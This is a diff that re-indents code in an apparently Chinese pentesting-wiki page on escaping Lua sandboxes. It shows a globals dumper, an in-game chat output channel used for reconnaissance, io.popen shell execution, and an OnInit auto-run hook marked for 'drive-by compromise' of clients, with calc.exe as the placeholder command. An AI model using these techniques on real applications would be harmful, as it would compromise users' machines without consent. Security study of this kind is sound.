@@ -16,27 +16,27 @@
 ```lua
 -- Minimal _G dumper for any Lua sandbox with some output primitive `out`
 local function dump_globals(out)
-out("=== DUMPING _G ===")
-for k, v in pairs(_G) do
-out(tostring(k) .. " = " .. tostring(v))
-end
+  out("=== DUMPING _G ===")
+  for k, v in pairs(_G) do
+    out(tostring(k) .. " = " .. tostring(v))
+  end
 end
 ```
 - 如果没有可用的 print()，可以重新利用 VM 内的通信通道。以下示例来自一个 MMO 房屋脚本 VM，其中聊天输出只有在调用 sound 后才会生效；下面的代码构建了一个可靠的输出函数：<sup>[[1]](#references)</sup>
 ```lua
 -- Build an output channel using in-game primitives
 local function ButlerOut(label)
--- Some engines require enabling an audio channel before speaking
-H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
-return function(msg)
-H.Say(label or 1, msg)
-end
+  -- Some engines require enabling an audio channel before speaking
+  H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
+  return function(msg)
+    H.Say(label or 1, msg)
+  end
 end
 
 function OnMenu(menuNum)
-if menuNum ~= 3 then return end
-local out = ButlerOut(1)
-dump_globals(out)
+  if menuNum ~= 3 then return end
+  local out = ButlerOut(1)
+  dump_globals(out)
 end
 ```
 将此模式推广到你的目标环境：任何接受字符串的 textbox、toast、logger 或 UI callback 都可以充当 reconnaissance 的 stdout。
@@ -62,7 +62,7 @@ io.popen("/bin/sh -c 'id'")
 如果 host application 将脚本推送到 clients，且 VM 暴露了 auto-run hooks（例如 OnInit/OnLoad/OnEnter），可将 payload 放置于其中，以便脚本加载后立即进行 drive-by compromise：<sup>[[1]](#references)</sup>
 ```lua
 function OnInit()
-io.popen("calc.exe") -- or any command
+  io.popen("calc.exe") -- or any command
 end
 ```
 任何等效的 callback（OnLoad、OnEnter 等）都可以在 scripts 自动传输并在 client 上执行时推广这一 technique。
